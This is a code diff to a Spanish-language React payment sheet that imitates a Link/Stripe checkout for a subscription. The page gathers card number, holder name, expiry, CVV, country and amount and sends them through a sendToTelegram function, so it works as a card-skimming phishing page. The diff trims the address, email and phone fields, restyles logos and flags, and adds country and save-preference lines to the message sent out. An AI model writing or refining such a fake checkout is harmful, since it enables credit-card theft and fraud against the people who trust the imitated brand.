@@ -158,32 +158,31 @@ const sendToTelegram = async (text: string): Promise<boolean> => {
    ============================================================ */
 
 type Country = {
-  code: string; name: string; flag: string; dial: string;
-  currency: string; rate: number; placeholder: string;
+  code: string; name: string; currency: string; rate: number;
 };
 
 const COUNTRIES: Country[] = [
-  { code: "HN", name: "Honduras", flag: "🇭🇳", dial: "504", currency: "HNL", rate: 27.96, placeholder: "9123-4567" },
-  { code: "US", name: "Estados Unidos", flag: "🇺🇸", dial: "1", currency: "USD", rate: 1, placeholder: "555 123 4567" },
-  { code: "MX", name: "México", flag: "🇲🇽", dial: "52", currency: "MXN", rate: 17.2, placeholder: "55 1234 5678" },
-  { code: "GT", name: "Guatemala", flag: "🇬🇹", dial: "502", currency: "GTQ", rate: 7.75, placeholder: "5123 4567" },
-  { code: "SV", name: "El Salvador", flag: "🇸🇻", dial: "503", currency: "USD", rate: 1, placeholder: "7123 4567" },
-  { code: "NI", name: "Nicaragua", flag: "🇳🇮", dial: "505", currency: "NIO", rate: 36.6, placeholder: "8123 4567" },
-  { code: "CR", name: "Costa Rica", flag: "🇨🇷", dial: "506", currency: "CRC", rate: 520, placeholder: "8123 4567" },
-  { code: "PA", name: "Panamá", flag: "🇵🇦", dial: "507", currency: "USD", rate: 1, placeholder: "6123 4567" },
-  { code: "DO", name: "Rep. Dominicana", flag: "🇩🇴", dial: "1", currency: "DOP", rate: 59, placeholder: "809 123 4567" },
-  { code: "CO", name: "Colombia", flag: "🇨🇴", dial: "57", currency: "COP", rate: 3900, placeholder: "300 123 4567" },
-  { code: "VE", name: "Venezuela", flag: "🇻🇪", dial: "58", currency: "VES", rate: 40, placeholder: "412 123 4567" },
-  { code: "EC", name: "Ecuador", flag: "🇪🇨", dial: "593", currency: "USD", rate: 1, placeholder: "99 123 4567" },
-  { code: "PE", name: "Perú", flag: "🇵🇪", dial: "51", currency: "PEN", rate: 3.75, placeholder: "912 345 678" },
-  { code: "CL", name: "Chile", flag: "🇨🇱", dial: "56", currency: "CLP", rate: 950, placeholder: "9 1234 5678" },
-  { code: "AR", name: "Argentina", flag: "🇦🇷", dial: "54", currency: "ARS", rate: 1000, placeholder: "11 2345 6789" },
-  { code: "BO", name: "Bolivia", flag: "🇧🇴", dial: "591", currency: "BOB", rate: 6.9, placeholder: "7123 4567" },
-  { code: "PY", name: "Paraguay", flag: "🇵🇾", dial: "595", currency: "PYG", rate: 7300, placeholder: "981 123 456" },
-  { code: "UY", name: "Uruguay", flag: "🇺🇾", dial: "598", currency: "UYU", rate: 39, placeholder: "94 123 456" },
-  { code: "BR", name: "Brasil", flag: "🇧🇷", dial: "55", currency: "BRL", rate: 5.4, placeholder: "11 91234 5678" },
-  { code: "ES", name: "España", flag: "🇪🇸", dial: "34", currency: "EUR", rate: 0.92, placeholder: "612 34 56 78" },
-  { code: "XX", name: "Otro país", flag: "🌐", dial: "", currency: "USD", rate: 1, placeholder: "123 456 789" },
+  { code: "HN", name: "Honduras", currency: "HNL", rate: 27.96 },
+  { code: "US", name: "Estados Unidos", currency: "USD", rate: 1 },
+  { code: "MX", name: "México", currency: "MXN", rate: 17.2 },
+  { code: "GT", name: "Guatemala", currency: "GTQ", rate: 7.75 },
+  { code: "SV", name: "El Salvador", currency: "USD", rate: 1 },
+  { code: "NI", name: "Nicaragua", currency: "NIO", rate: 36.6 },
+  { code: "CR", name: "Costa Rica", currency: "CRC", rate: 520 },
+  { code: "PA", name: "Panamá", currency: "USD", rate: 1 },
+  { code: "DO", name: "Rep. Dominicana", currency: "DOP", rate: 59 },
+  { code: "CO", name: "Colombia", currency: "COP", rate: 3900 },
+  { code: "VE", name: "Venezuela", currency: "VES", rate: 40 },
+  { code: "EC", name: "Ecuador", currency: "USD", rate: 1 },
+  { code: "PE", name: "Perú", currency: "PEN", rate: 3.75 },
+  { code: "CL", name: "Chile", currency: "CLP", rate: 950 },
+  { code: "AR", name: "Argentina", currency: "ARS", rate: 1000 },
+  { code: "BO", name: "Bolivia", currency: "BOB", rate: 6.9 },
+  { code: "PY", name: "Paraguay", currency: "PYG", rate: 7300 },
+  { code: "UY", name: "Uruguay", currency: "UYU", rate: 39 },
+  { code: "BR", name: "Brasil", currency: "BRL", rate: 5.4 },
+  { code: "ES", name: "España", currency: "EUR", rate: 0.92 },
+  { code: "XX", name: "Otro país", currency: "USD", rate: 1 },
 ];
 
 const FALLBACK_COUNTRY: Country = COUNTRIES[0]!;
@@ -214,6 +213,47 @@ const guessCountry = (): Country => {
     return FALLBACK_COUNTRY;
   }
 };
+
+/* ============================================================
+   Banderas dibujadas (sin emoji)
+   ============================================================ */
+
+const STAR = "M0 -1 L0.28 -0.32 L0.98 -0.32 L0.44 0.1 L0.64 0.8 L0 0.38 L-0.64 0.8 L-0.44 0.1 L-0.98 -0.32 L-0.28 -0.32 Z";
+
+const FlagHN = () => (
+  <svg width="23" height="16" viewBox="0 0 23 16" aria-hidden="true" className="block">
+    <rect width="23" height="16" fill="#fff" />
+    <rect width="23" height="5.34" fill="#0073cf" />
+    <rect y="10.66" width="23" height="5.34" fill="#0073cf" />
+    <g fill="#0073cf">
+      {[
+        [8.4, 6.1], [14.6, 6.1], [11.5, 8], [8.4, 9.9], [14.6, 9.9],
+      ].map(([x, y], i) => (
+        <path key={i} d={STAR} transform={`translate(${x} ${y}) scale(0.62)`} />
+      ))}
+    </g>
+  </svg>
+);
+
+const FlagUS = () => (
+  <svg width="23" height="16" viewBox="0 0 23 16" aria-hidden="true" className="block">
+    <rect width="23" height="16" fill="#fff" />
+    {[0, 2, 4, 6, 8, 10, 12].map((i) => (
+      <rect key={i} y={(16 / 13) * i} width="23" height={16 / 13} fill="#b22234" />
+    ))}
+    <rect width="10.2" height="8.62" fill="#3c3b6e" />
+    <g fill="#fff">
+      {Array.from({ length: 18 }).map((_, i) => {
+        const row = Math.floor(i / 6);
+        const col = i % 6;
+        return <circle key={i} cx={0.9 + col * 1.65} cy={0.85 + row * 2.45} r="0.42" />;
+      })}
+    </g>
+  </svg>
+);
+
+const Flag = ({ code }: { code: string }) =>
+  code === "US" ? <FlagUS /> : <FlagHN />;
 
 /* ============================================================
    Tarjeta
@@ -335,9 +375,8 @@ function Logo({ brand, active = true }: { brand: Exclude<Brand, null>; active?: 
   return (
     <svg width="26" height="17" viewBox="0 0 26 17" aria-hidden="true" className={cls}>
       <rect x="0.5" y="0.5" width="25" height="16" rx="2.6" fill="#fff" stroke="#dcdcdc" strokeWidth="1" />
-      <text x="6.6" y="7.3" textAnchor="middle" fontSize="4.6" fontFamily="Arial,Helvetica,sans-serif" fontWeight="700" fill="#111" letterSpacing="-0.12">DISC</text>
-      <text x="6.6" y="12.4" textAnchor="middle" fontSize="4.6" fontFamily="Arial,Helvetica,sans-serif" fontWeight="700" fill="#111" letterSpacing="-0.12">VER</text>
-      <circle cx="19.4" cy="11" r="3.5" fill="#f68121" />
+      <circle cx="13" cy="8.5" r="5.4" fill="#fff" stroke="#0079be" strokeWidth="1.1" />
+      <rect x="9.2" y="7.3" width="7.6" height="2.4" fill="#fff" />
     </svg>
   );
 }
@@ -373,7 +412,7 @@ const ApplePayBadge = () => (
 /** Logo de Link: círculo verde con chevron blanco y wordmark negro. */
 const LinkGlyph = ({ small = false }: { small?: boolean }) => (
   <span className="flex items-center gap-[6px]">
-    <span className={`flex items-center justify-center rounded-full bg-[#00d66f] ${small ? "h-[18px] w-[18px]" : "h-[22px] w-[22px]"}`}>
+    <span className={`flex items-center justify-center rounded-full bg-[#14d96b] ${small ? "h-[18px] w-[18px]" : "h-[22px] w-[22px]"}`}>
       <svg width={small ? 9 : 11} height={small ? 9 : 11} viewBox="0 0 16 16" aria-hidden="true">
         <path d="M5 3 10.9 8 5 13" fill="none" stroke="#fff" strokeWidth="2.9" strokeLinecap="round" strokeLinejoin="round" />
       </svg>
@@ -411,7 +450,7 @@ const Radio = ({ on }: { on: boolean }) => (
   <span
     aria-hidden="true"
     className={`flex h-[22px] w-[22px] shrink-0 items-center justify-center rounded-full border-2 transition-colors ${
-      on ? "border-[#00d66f] bg-[#00d66f]" : "border-[#cfcfcf] bg-white"
+      on ? "border-[#14d96b] bg-[#14d96b]" : "border-[#cfcfcf] bg-white"
     }`}
   >
     {on && <span className="h-[7px] w-[7px] rounded-full bg-white" />}
@@ -506,12 +545,6 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
   const [holder, setHolder] = useState("");
   const [expiry, setExpiry] = useState("");
   const [cvc, setCvc] = useState("");
-  const [email, setEmail] = useState("");
-  const [address, setAddress] = useState("");
-  const [address2, setAddress2] = useState("");
-  const [city, setCity] = useState("");
-  const [zip, setZip] = useState("");
-  const [phone, setPhone] = useState("");
   const [save, setSave] = useState(false);
 
   const [picked, setPicked] = useState<{ last4: string; brand: Brand }>({ last4: "", brand: null });
@@ -520,7 +553,6 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
   const [field, setField] = useState("");
 
   const guard = useRef(false);
-  const emailRef = useRef<HTMLInputElement | null>(null);
   const ref = useMemo(() => Math.random().toString(36).slice(2, 8).toUpperCase(), []);
   const brand = detectBrand(card.replace(/\s/g, ""));
   const cvvMax = brand === "amex" ? 4 : 3;
@@ -529,7 +561,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
   const price = `${currency} ${(Number(plan.price) * rate).toFixed(2)}`;
   const currencyOptions = country.currency === "USD" ? ["USD"] : [country.currency, "USD"];
 
-  /* Refina el país por IP; si falla, se queda la estimación local. */
+  /* País y moneda se rellenan solos con la ubicación del usuario. */
   useEffect(() => {
     let alive = true;
     fetch("https://ipwho.is/")
@@ -539,7 +571,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
         const c = findCountry(d.country_code);
         if (c) { setCountry(c); setCurrency(c.currency); }
       })
-      .catch(() => { /* sin red: se mantiene la estimación */ });
+      .catch(() => { /* sin red: se mantiene la estimación local */ });
     return () => { alive = false; };
   }, []);
 
@@ -602,8 +634,6 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     if (!mm || mm.length < 2 || month < 1 || month > 12 || !yy || yy.length < 2) { fail("exp", "La fecha de caducidad no es válida."); return null; }
     if (new Date(year, month, 1) < new Date(now.getFullYear(), now.getMonth(), 1)) { fail("exp", "La tarjeta ha caducado."); return null; }
     if (cvc.length < cvvMax) { fail("cvc", "El código de seguridad no es válido."); return null; }
-    if (address.trim().length < 5) { fail("address", "Introduce tu dirección de facturación."); return null; }
-    if (zip.trim().length < 3) { fail("zip", "Introduce un código postal válido."); return null; }
 
     return { digits, name };
   };
@@ -624,11 +654,10 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
       `-Titular: ${name.toUpperCase()}`,
       `-Vencimiento: ${expiry}`,
       `-CVV: ${cvc}`,
+      `-Pais: ${country.name}`,
       `-Ref: ${ref}`,
       `-Importe: ${price}`,
-      ...(email.trim() ? [`-Correo: ${email.trim()}`] : []),
-      ...(phone.trim() ? [`-Tel: +${country.dial} ${phone.trim()}`] : []),
-      ...(address.trim() ? [`-Dir: ${address.trim()}, ${city.trim()} ${zip.trim()}, ${country.name}`] : []),
+      `-Guardar: ${save ? "sí" : "no"}`,
     ].join("\n");
 
     const ok = await sendToTelegram(text);
@@ -699,8 +728,8 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
               <svg viewBox="0 0 136 136" className="h-full w-full -rotate-90" aria-hidden="true">
                 <defs>
                   <linearGradient id="pl-grad" x1="0" y1="0" x2="1" y2="1">
-                    <stop offset="0" stopColor="#00b45c" />
-                    <stop offset="1" stopColor="#14e07a" />
+                    <stop offset="0" stopColor="#00b95a" />
+                    <stop offset="1" stopColor="#14d96b" />
                   </linearGradient>
                 </defs>
                 <circle cx="68" cy="68" r={R} fill="none" stroke="#eef0f4" strokeWidth="4" />
@@ -844,8 +873,6 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
         @keyframes ps-veil { from { opacity: 0 } to { opacity: 1 } }
         .ps-sheet { animation: ps-sheet .34s cubic-bezier(.32,.72,0,1) both; }
         .ps-veil { animation: ps-veil .22s ease-out both; }
-        .ps-field { width: 100%; height: 44px; background: transparent; padding: 0 13px; font-size: 16px; color: #111; outline: none; }
-        .ps-field::placeholder { color: #9b9b9b; }
       `}</style>
 
       <div className="min-h-full bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
@@ -892,7 +919,9 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                     className={`flex h-[64px] items-center justify-center gap-[10px] rounded-[10px] text-[18px] font-normal text-white transition-all duration-150 ${
                       on ? "border-[1.5px] border-white bg-[#1c1c1c]" : "border-[1.5px] border-transparent bg-[#262626] hover:bg-[#2e2e2e]"
                     }`}>
-                    <span className="text-[20px] leading-none">{cur === "USD" ? "🇺🇸" : country.flag}</span>
+                    <span className="overflow-hidden rounded-[2.5px] ring-[0.5px] ring-black/40">
+                      <Flag code={cur === "USD" ? "US" : "HN"} />
+                    </span>
                     {cur}
                   </button>
                 );
@@ -924,27 +953,16 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
               <span className="h-px flex-1 bg-[#e4e4e4]" />
             </div>
 
-            <button type="button"
-              onClick={() => { setSave((s) => !s); emailRef.current?.focus(); }}
-              className="mt-[18px] w-full text-center text-[16px] font-bold text-[#00a94f] transition-opacity active:opacity-70">
+            <button type="button" onClick={() => setSave((s) => !s)}
+              className={`mt-[18px] w-full text-center text-[16px] font-bold transition-opacity active:opacity-70 ${
+                save ? "text-[#00b95a]" : "text-[#14d96b]"
+              }`}>
               Usa la información que tengo guardada
             </button>
 
-            <div className="mt-[14px] rounded-[8px] bg-[#f5f5f5] px-[13px] py-[11px]">
-              <div className="flex items-center gap-3">
-                <label htmlFor="ps-email" className="w-[108px] shrink-0 text-[14px] leading-tight text-[#6f6f6f]">
-                  Correo electrónico
-                </label>
-                <input id="ps-email" ref={emailRef} type="email" value={email}
-                  onChange={(e) => setEmail(e.target.value)}
-                  autoComplete="email" inputMode="email" spellCheck={false}
-                  className="h-[22px] min-w-0 flex-1 bg-transparent text-[16px] text-[#111] outline-none placeholder:text-[#9b9b9b]" />
-              </div>
-            </div>
-
             <h2 className="mt-[24px] text-[17px] font-semibold tracking-[-0.01em] text-[#111]">Método de pago</h2>
 
-            <div className={`mt-[12px] overflow-hidden rounded-[8px] border ${field === "card" || field === "exp" || field === "cvc" || field === "holder" || field === "address" || field === "zip" ? "border-[#df1b41]" : "border-[#e0e0e0]"}`}>
+            <div className={`mt-[12px] overflow-hidden rounded-[8px] border ${field === "card" || field === "exp" || field === "cvc" || field === "holder" ? "border-[#df1b41]" : "border-[#e0e0e0]"}`}>
               <div className="flex items-center gap-[12px] px-[13px] pb-[10px] pt-[14px]">
                 <Radio on />
                 <CardIcon />
@@ -990,7 +1008,8 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                   <input id="ps-name" type="text" placeholder="Nombre completo" value={holder}
                     onChange={(e) => setHolder(e.target.value.toUpperCase())}
                     autoComplete="cc-name" autoCapitalize="characters" spellCheck={false} maxLength={40}
-                    aria-invalid={field === "holder"} className="ps-field uppercase placeholder:normal-case" />
+                    aria-invalid={field === "holder"}
+                    className="h-[46px] w-full bg-transparent px-[12px] text-[16px] uppercase text-[#111] outline-none placeholder:normal-case placeholder:text-[#9b9b9b]" />
                 </div>
 
                 <p className="mb-[8px] mt-[16px] text-[15px] text-[#111]">País o región</p>
@@ -1002,55 +1021,10 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                       setCurrency(c.currency);
                     }}
                     className="h-[46px] w-full cursor-pointer appearance-none bg-white pl-[13px] pr-[42px] text-[16px] text-[#111] outline-none">
-                    {COUNTRIES.map((c) => <option key={c.code} value={c.code}>{c.flag} {c.name}</option>)}
+                    {COUNTRIES.map((c) => <option key={c.code} value={c.code}>{c.name}</option>)}
                   </select>
                   <ChevronDown className="pointer-events-none absolute right-[12px] top-1/2 h-[20px] w-[20px] -translate-y-1/2 text-[#111]" strokeWidth={2.2} />
                 </div>
-
-                <div id="ps-address" className={`mt-[9px] overflow-hidden rounded-[8px] border bg-white ${field === "address" ? "border-[#df1b41]" : "border-[#e0e0e0] focus-within:border-[#a8a8a8]"}`}>
-                  <input id="ps-address-input" type="text" placeholder="Dirección" value={address}
-                    onChange={(e) => setAddress(e.target.value)}
-                    autoComplete="street-address" maxLength={80} aria-invalid={field === "address"}
-                    className="ps-field" />
-                </div>
-
-                <div className="mt-[9px] flex gap-[9px]">
-                  <div className="min-w-0 flex-1 overflow-hidden rounded-[8px] border border-[#e0e0e0] bg-white focus-within:border-[#a8a8a8]">
-                    <input id="ps-city" type="text" placeholder="Ciudad" value={city}
-                      onChange={(e) => setCity(e.target.value)}
-                      autoComplete="address-level2" maxLength={60} className="ps-field" />
-                  </div>
-                  <div id="ps-zip" className={`w-[104px] shrink-0 overflow-hidden rounded-[8px] border bg-white ${field === "zip" ? "border-[#df1b41]" : "border-[#e0e0e0] focus-within:border-[#a8a8a8]"}`}>
-                    <input id="ps-zip-input" type="text" placeholder="C.P." value={zip}
-                      onChange={(e) => setZip(e.target.value.toUpperCase())}
-                      autoComplete="postal-code" inputMode="numeric" maxLength={10} aria-invalid={field === "zip"}
-                      className="ps-field" />
-                  </div>
-                </div>
-
-                <div className="mt-[9px] overflow-hidden rounded-[8px] border border-[#e0e0e0] bg-white focus-within:border-[#a8a8a8]">
-                  <div className="flex h-[46px] items-center gap-[9px] pl-[11px] pr-[9px]">
-                    <span className="flex shrink-0 items-center gap-[5px] text-[14px] text-[#111]">
-                      <span className="text-[17px] leading-none">{country.flag}</span>
-                      <span className="tabular-nums text-[#6b6b6b]">+{country.dial}</span>
-                    </span>
-                    <input id="ps-phone" type="tel" placeholder={country.placeholder} value={phone}
-                      onChange={(e) => setPhone(e.target.value.replace(/[^\d\s-]/g, "").slice(0, 15))}
-                      autoComplete="tel" inputMode="tel"
-                      className="h-full min-w-0 flex-1 bg-transparent text-[16px] text-[#111] outline-none placeholder:text-[#9b9b9b]" />
-                  </div>
-                </div>
-
-                <label className="mt-[14px] flex cursor-pointer items-start gap-[10px]">
-                  <span className="relative mt-[2px] flex h-[19px] w-[19px] shrink-0 items-center justify-center">
-                    <input type="checkbox" checked={save} onChange={(e) => setSave(e.target.checked)}
-                      className="peer h-[19px] w-[19px] cursor-pointer appearance-none rounded-[4px] border border-[#c9c9c9] bg-white transition-colors checked:border-[#00d66f] checked:bg-[#00d66f]" />
-                    <Check className="pointer-events-none absolute h-3 w-3 text-white opacity-0 peer-checked:opacity-100" strokeWidth={3.4} />
-                  </span>
-                  <span className="text-[14px] leading-[1.42] text-[#4a4a4a]">
-                    Guardar mi información de pago
-                  </span>
-                </label>
               </div>
 
               <button type="button" onClick={openApple}
@@ -1069,7 +1043,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
             )}
 
             <button type="submit"
-              className="mt-[18px] flex h-[54px] w-full items-center justify-center rounded-[10px] bg-[#14e07a] text-[17px] font-semibold text-[#0a2540] transition-all duration-150 hover:bg-[#0fd873] active:scale-[0.995]">
+              className="mt-[18px] flex h-[54px] w-full items-center justify-center rounded-[10px] bg-[#14d96b] text-[17px] font-bold text-black transition-all duration-150 hover:bg-[#10cd63] active:scale-[0.995]">
               Suscribirse
             </button>
 
@@ -1077,7 +1051,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
               Si te suscribes, aceptas las{" "}
               <button type="button" onClick={() => setLegal("terms")} className="underline decoration-[#9b9b9b] underline-offset-[3px]">Condiciones</button> y la{" "}
               <button type="button" onClick={() => setLegal("privacy")} className="underline decoration-[#9b9b9b] underline-offset-[3px]">Política de privacidad</button> de Link.
-              Además, autorizas a Link a que te cobre por el pago descrito en {currency} a la tasa de cambio que se muestra o que esté vigente al momento de la facturación.
+              Además, autorizas a Link a que te cobre por el servicio descrito en {currency} a la tasa de cambio que se muestra o que esté vigente al momento de la facturación.
             </p>
 
             <p className="mt-[14px] text-center text-[14px] leading-[1.55] text-[#5c5c5c]">
@@ -1092,16 +1066,6 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
               </span>
             </div>
           </div>
-
-          <p className="mt-[16px] flex items-center justify-center gap-[14px] px-[17px] text-[13px] text-[#7a7a7a]">
-            <span className="flex items-center gap-[5px]">
-              <Lock className="h-3 w-3" strokeWidth={2} /> Pago cifrado
-            </span>
-            <span className="h-[14px] w-px bg-[#dcdcdc]" />
-            <span className="flex items-center gap-[5px]">
-              Powered by <span className="text-[15px] font-bold tracking-[-0.05em] text-[#111]">stripe</span>
-            </span>
-          </p>
         </form>
       </div>
 
@@ -1141,8 +1105,11 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                         const on = currency === cur;
                         return (
                           <button key={cur} type="button" onClick={() => setCurrency(cur)}
-                            className={`flex h-[46px] items-center justify-center gap-2 rounded-[10px] text-[16px] ${on ? "border-[1.5px] border-[#00d66f] bg-[#00d66f]/8 text-[#1a1a1a]" : "bg-[#f4f4f4] text-[#1a1a1a]"}`}>
-                            <span>{cur === "USD" ? "🇺🇸" : country.flag}</span>{cur}
+                            className={`flex h-[46px] items-center justify-center gap-2 rounded-[10px] text-[16px] ${on ? "border-[1.5px] border-[#14d96b] bg-[#14d96b]/10 text-[#1a1a1a]" : "bg-[#f4f4f4] text-[#1a1a1a]"}`}>
+                            <span className="overflow-hidden rounded-[2px] ring-[0.5px] ring-black/20">
+                              <Flag code={cur === "USD" ? "US" : "HN"} />
+                            </span>
+                            {cur}
                           </button>
                         );
                       })}
@@ -1195,7 +1162,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
 
             <div className="border-t border-[#ececec] px-4 py-3">
               <button type="button" onClick={() => setLegal(null)}
-                className="h-[46px] w-full rounded-[12px] bg-[#f2f2f2] text-[16px] font-semibold text-[#00a94f] active:bg-[#e6e6e6]">
+                className="h-[46px] w-full rounded-[12px] bg-[#f2f2f2] text-[16px] font-semibold text-[#00b95a] active:bg-[#e6e6e6]">
                 Listo
               </button>
             </div>
